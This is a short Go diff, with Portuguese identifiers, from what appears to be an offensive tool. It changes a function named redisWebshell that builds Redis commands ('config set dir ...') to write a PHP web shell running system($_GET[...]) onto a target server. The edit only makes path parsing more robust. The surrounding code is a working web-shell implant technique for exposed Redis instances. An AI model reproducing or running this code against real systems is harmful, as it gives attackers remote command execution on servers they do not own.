@@ -271,8 +271,11 @@ func tokeniza(s string) []string {
 }
 
 func redisWebshell(caminho, shellVar string) string {
-	dir := caminho[:strings.LastIndex(caminho, "/")]
-	file := caminho[strings.LastIndex(caminho, "/")+1:]
+	dir, file := ".", caminho
+	if i := strings.LastIndex(caminho, "/"); i >= 0 {
+		dir = caminho[:i]
+		file = caminho[i+1:]
+	}
 	shell := fmt.Sprintf("\"\\n\\n<?php system($_GET[%s]); ?>\\n\\n\"", shellVar)
 	return strings.Join([]string{
 		"config set dir " + dir,
